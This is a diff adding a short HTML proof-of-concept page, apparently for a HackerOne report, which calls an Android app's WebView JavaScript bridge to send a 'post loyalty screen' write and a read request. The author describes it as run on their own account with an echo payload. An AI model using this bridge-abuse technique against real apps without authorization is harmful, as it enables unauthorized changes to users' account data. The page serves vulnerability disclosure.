@@ -1,0 +1,20 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>bridge-escalation-v4</title></head>
+<body>
+<p>PoC v4: bridge write demo — elcaucano — HackerOne. Own account, operator-approved, echo payload.</p>
+<div id="log"></div>
+<script>
+function log(t){ var d=document.createElement("div"); d.style.fontSize="11px"; d.style.borderTop="1px solid #ccc"; d.textContent=t; document.getElementById("log").appendChild(d); }
+window.callWebView = function(o){ log("CALLBACK: " + JSON.stringify(o)); };
+function post(action, data) {
+  try { window.Android.postMessage(JSON.stringify({ action: action, data: data || {} })); log("SENT: " + action); }
+  catch (e) { log("ERR " + action + ": " + e); }
+}
+// write with payload (echo of the GET response — innocuous, reversible)
+post("request_post_loyalty_screen", { request_id: "poc4-post", payload: {"segments":{}} });
+// baseline read for correlation
+post("request_get_loyalty_screen", { request_id: "poc4-get" });
+</script>
+</body>
+</html>
